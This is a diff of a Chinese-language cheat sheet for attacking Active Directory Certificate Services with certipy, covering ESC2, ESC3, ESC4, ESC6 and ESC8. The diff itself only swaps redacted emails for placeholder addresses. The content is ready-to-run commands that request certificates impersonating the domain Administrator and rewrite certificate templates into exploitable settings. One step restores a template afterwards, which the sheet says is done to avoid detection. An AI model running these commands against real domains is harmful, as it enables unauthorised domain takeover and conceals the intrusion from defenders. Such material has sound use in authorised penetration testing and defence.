@@ -17,7 +17,7 @@ _利用ESC2模板配置错误_
 > 探测ESC2模板
 _platform: linux_
 ```
-certipy find -u <EMAIL-REDACTED> -p password -dc-ip DC_IP
+certipy find -u user@domain.com -p password -dc-ip DC_IP
 查找Any Purpose或CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT模板
 ```
 
@@ -25,7 +25,7 @@ certipy find -u <EMAIL-REDACTED> -p password -dc-ip DC_IP
 > 请求管理员证书
 _platform: linux_
 ```
-certipy req -u <EMAIL-REDACTED> -p password -ca CA_NAME -target DC_IP -template VULNERABLE_TEMPLATE -upn <EMAIL-REDACTED>
+certipy req -u user@domain.com -p password -ca CA_NAME -target DC_IP -template VULNERABLE_TEMPLATE -upn administrator@domain.com
 ```
 **语法解析：**
 - `-template` — 指定易受攻击模板 _parameter_
@@ -65,7 +65,7 @@ _利用ESC3注册代理配置错误_
 > 探测ESC3配置
 _platform: linux_
 ```
-certipy find -u <EMAIL-REDACTED> -p password -dc-ip DC_IP
+certipy find -u user@domain.com -p password -dc-ip DC_IP
 查找具有Enrollment Agent权限的模板
 ```
 
@@ -73,7 +73,7 @@ certipy find -u <EMAIL-REDACTED> -p password -dc-ip DC_IP
 > 获取注册代理证书
 _platform: linux_
 ```
-certipy req -u <EMAIL-REDACTED> -p password -ca CA_NAME -template EnrollmentAgent
+certipy req -u user@domain.com -p password -ca CA_NAME -template EnrollmentAgent
 获取注册代理证书
 ```
 
@@ -81,7 +81,7 @@ certipy req -u <EMAIL-REDACTED> -p password -ca CA_NAME -template EnrollmentAgen
 > 代表管理员请求证书
 _platform: linux_
 ```
-certipy req -u <EMAIL-REDACTED> -p password -ca CA_NAME -template User -on-behalf-of DOMAIN\\Administrator -pfx agent.pfx
+certipy req -u user@domain.com -p password -ca CA_NAME -template User -on-behalf-of DOMAIN\\Administrator -pfx agent.pfx
 ```
 **语法解析：**
 - `-on-behalf-of` — 代表其他用户请求 _parameter_
@@ -113,7 +113,7 @@ _利用ESC4模板权限配置错误_
 > 探测模板权限
 _platform: linux_
 ```
-certipy find -u <EMAIL-REDACTED> -p password -dc-ip DC_IP
+certipy find -u user@domain.com -p password -dc-ip DC_IP
 查找用户有写权限的模板
 ```
 
@@ -121,7 +121,7 @@ certipy find -u <EMAIL-REDACTED> -p password -dc-ip DC_IP
 > 修改模板配置
 _platform: linux_
 ```
-certipy template -u <EMAIL-REDACTED> -p password -template VULNERABLE_TEMPLATE -save-old
+certipy template -u user@domain.com -p password -template VULNERABLE_TEMPLATE -save-old
 修改模板为ESC1配置
 ```
 
@@ -129,7 +129,7 @@ certipy template -u <EMAIL-REDACTED> -p password -template VULNERABLE_TEMPLATE -
 > 请求管理员证书
 _platform: linux_
 ```
-certipy req -u <EMAIL-REDACTED> -p password -ca CA_NAME -template VULNERABLE_TEMPLATE -upn <EMAIL-REDACTED>
+certipy req -u user@domain.com -p password -ca CA_NAME -template VULNERABLE_TEMPLATE -upn administrator@domain.com
 ```
 **语法解析：**
 - `-save-old` — 保存原配置以便恢复 _parameter_
@@ -139,7 +139,7 @@ certipy req -u <EMAIL-REDACTED> -p password -ca CA_NAME -template VULNERABLE_TEM
 > 恢复模板配置
 _platform: linux_
 ```
-certipy template -u <EMAIL-REDACTED> -p password -template VULNERABLE_TEMPLATE -configuration old_config.json
+certipy template -u user@domain.com -p password -template VULNERABLE_TEMPLATE -configuration old_config.json
 恢复原配置避免检测
 ```
 
@@ -169,7 +169,7 @@ _利用ESC6编辑标志配置错误_
 > 探测CA配置
 _platform: linux_
 ```
-certipy find -u <EMAIL-REDACTED> -p password -dc-ip DC_IP
+certipy find -u user@domain.com -p password -dc-ip DC_IP
 查找EDITF_ATTRIBUTESUBJECTALTNAME2标志
 ```
 
@@ -177,7 +177,7 @@ certipy find -u <EMAIL-REDACTED> -p password -dc-ip DC_IP
 > 请求管理员证书
 _platform: linux_
 ```
-certipy req -u <EMAIL-REDACTED> -p password -ca CA_NAME -template User -alt <EMAIL-REDACTED>
+certipy req -u user@domain.com -p password -ca CA_NAME -template User -alt administrator@domain.com
 使用-alt参数指定SAN
 ```
 **语法解析：**
@@ -217,7 +217,7 @@ _利用ESC8 HTTP端点进行NTLM中继_
 > 探测HTTP端点
 _platform: linux_
 ```
-certipy find -u <EMAIL-REDACTED> -p password -dc-ip DC_IP
+certipy find -u user@domain.com -p password -dc-ip DC_IP
 查找HTTP证书端点
 ```
 
